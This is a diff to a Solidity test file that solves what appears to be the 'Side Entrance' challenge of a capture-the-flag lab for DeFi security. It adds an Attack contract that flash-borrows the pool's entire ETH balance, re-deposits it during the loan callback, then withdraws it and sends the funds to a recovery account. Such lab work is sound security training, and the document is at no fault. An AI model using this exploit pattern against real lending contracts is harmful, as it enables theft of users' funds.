@@ -45,7 +45,7 @@ contract SideEntranceChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_sideEntrance() public checkSolvedByPlayer {
-        
+        (new Attack(pool)).exploit(payable(recovery));
     }
 
     /**
@@ -55,4 +55,24 @@ contract SideEntranceChallenge is Test {
         assertEq(address(pool).balance, 0, "Pool still has ETH");
         assertEq(recovery.balance, ETHER_IN_POOL, "Not enough ETH in recovery account");
     }
+}
+
+contract Attack {
+    SideEntranceLenderPool pool;
+
+    constructor(SideEntranceLenderPool _pool) {
+        pool = _pool;
+    }
+
+    function exploit(address payable recovery) public {
+        pool.flashLoan(address(pool).balance);
+        pool.withdraw();
+        recovery.transfer(1_000 ether);
+    }
+
+    function execute() external payable {
+        pool.deposit{value: address(this).balance}();
+    }
+
+    fallback() external payable {}
 }
